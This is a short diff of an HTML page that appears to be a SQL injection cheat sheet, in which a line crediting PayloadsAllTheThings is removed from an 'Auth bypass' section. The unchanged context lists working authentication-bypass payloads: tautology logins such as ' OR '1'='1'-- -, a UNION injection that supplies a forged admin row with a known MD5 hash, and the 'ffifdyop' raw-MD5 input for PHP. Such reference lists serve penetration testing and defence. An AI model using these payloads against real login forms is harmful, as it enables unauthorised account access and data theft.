@@ -392,7 +392,6 @@ a valid JSON 1st arg and an invalid path.</p>
 CTE). It's approximate.</p>
 </blockquote>
 <h1 id="bypass-and-evasion">Bypass and evasion</h1>
-<p>Payloads adapted from PayloadsAllTheThings (SQL Injection).</p>
 <h2 id="auth-bypass">Auth bypass</h2>
 <pre><code><span class="ln">' OR '1'='1'-- -</span><span class="ln">' or 1=1 limit 1-- -</span><span class="ln"><span class="c-cmt"># Password via UNION (if the app compares an unsalted MD5): the hash is MD5('P@ssw0rd')</span></span><span class="ln">admin' AND 1=0 UNION ALL SELECT 'admin','161ebd7d45089b3446ee4e0d86dbcf92'-- -</span><span class="ln"><span class="c-cmt"># Raw-MD5 trick in PHP md5($pass,true): use as input  ffifdyop</span></span><span class="ln blank">&nbsp;</span></code></pre>
 <blockquote>
